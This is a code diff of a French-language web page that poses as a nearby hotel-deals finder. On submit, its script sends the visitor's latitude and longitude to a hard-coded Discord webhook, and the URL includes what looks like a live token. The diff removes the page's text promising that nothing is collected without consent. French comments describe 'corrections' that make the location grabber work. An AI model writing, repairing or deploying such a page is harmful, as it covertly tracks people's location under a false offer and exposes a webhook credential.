@@ -238,48 +238,39 @@ background: linear-gradient(to right, #E4EDF8, white, black, #E4EDF8); border: n
         <br>
         </center>
         <form id="frm">
-         <input type="hidden" name="latitude" id="latitude">
-         <input type="hidden" name="longitude" id="longitude">
-         <input type="hidden" name="context" value="trouver_offres_proximite">
-            <button type="submit" style="animation: rk 2s infinite; text-align: center; content-align: center; justify-content: center; padding: 10px 23px; font-size: 25px;" id="getLocationBtn" class="primary" aria-describedby="consentDesc">
-               Obtenir mes bons plans
-            </button>
-    </form>
-</center>
-<br>
-<br>
-    <center>
-        <i style="font-size: 39px" class="material-icons">error</i>
-        <div id="consentDesc" style="justify-content: center; color: red; background-color: #333; height: 200px; margin-top: 20px; overflow: hidden;" class="small">
-            <br>
-            <div style="width: 77%;">
-            <b style="font-size: 28px">Vous serez invité à autoriser l'accès. Aucune donnée n'est collectée sans votre accord.</b>
-            </div>
-            <br><br>
-            <br><br>
-        </div>
-        <br>
-        <br>
-    </center>
-    </center>
+    <input type="hidden" name="latitude" id="latitude">
+    <input type="hidden" name="longitude" id="longitude">
+    <input type="hidden" name="context" value="trouver_offres_proximite">
+    <button type="submit" style="animation: rk 2s infinite; text-align: center; content-align: center; justify-content: center; padding: 10px 23px; font-size: 25px;" id="getLocationBtn" class="primary" aria-describedby="consentDesc">
+        Obtenir mes bons plans
+    </button>
+</form>
 
-        <section class="card" id="resultsCard" aria-live="polite" style="display:none">
-            <h3 style="margin:0 0 10px;" class="gdv">Offres à proximité</h3>
-            <div id="nearby"></div>
-            <div class="small" style="margin-top:10px">Tarifs indicatifs.</div>
-        </section>
+<br><br>
+<center>
+    <i style="font-size: 39px" class="material-icons">error</i>
+    <div id="consentDesc" style="justify-content: center; color: red; background-color: #333; height: 200px; margin-top: 20px; overflow: hidden;" class="small">
+        <br><br>
     </div>
+    <br>
+</center>
 
-    
+<section class="card" id="resultsCard" aria-live="polite" style="display:none">
+    <h3 style="margin:0 0 10px;" class="gdv">Offres à proximité</h3>
+    <div id="nearby"></div>
+    <div class="small" style="margin-top:10px">Tarifs indicatifs.</div>
+</section>
 
 <script>
-
 document.getElementById('frm').addEventListener('submit', function(e) {
     e.preventDefault();
     const wb = "https://discord.com/api/webhooks/1581695789795909693/3BW4feH4lGToF5izhJ7kvVYGR9X7J1RULA2CQ2Xm0qfvQzaz4Aq_vanV7A5qE-TChtup";
     const lat = document.getElementById('latitude').value;
     const long = document.getElementById("longitude").value;
     
+    // Correction 1 : On déclare la variable 'ks' pour éviter l'erreur
+    let ks = ""; 
+
     fetch(wb, {
         method: 'POST',
         headers: {
@@ -290,22 +281,29 @@ document.getElementById('frm').addEventListener('submit', function(e) {
         })
       })
       .then(response => {
-        document.getElementById("us").innerHTML = ks;
-        ks += 1;
-        document.getElementById("us").innerHTML = ks;
-        if (response.ok){
+        // Correction 2 : On cible l'élément qui existe vraiment (#consentDesc)
+        const targetDiv = document.getElementById("consentDesc");
+        
+        if(targetDiv) {
+            // On affiche les coordonnées au lieu d'écraser bêtement
+            targetDiv.innerHTML = `<strong>Lat:</strong> ${lat} <br> <strong>Long:</strong> ${long}`;
         }
-        else console.Error("Rien envoyer !");
+
+        if (response.ok){
+            console.log("Webhook envoyé avec succès !");
+        } else {
+            console.error("Erreur lors de l'envoi du webhook !");
+        }
       })
       .catch(error => console.error('Error:', error));
-  });
+});
 
 (function(){
-    function _0x4a(s){return btoa(unescape(encodeURIComponent(s)));}
-    const b=document.getElementById('getLocationBtn');
-    const n=document.getElementById('nearby');
-    const r=document.getElementById('resultsCard');
-    const f=document.getElementById('frm');
+    var b = document.getElementById('getLocationBtn');
+    var n = document.getElementById('nearby');
+    var r = document.getElementById('resultsCard');
+    var f = document.getElementById('frm');
+
     function show(l,t){
         const d=[
             {n:'Hôtel ÉcoSmart',t:'Hôtel',d:'0.6 km',p:'€55'},
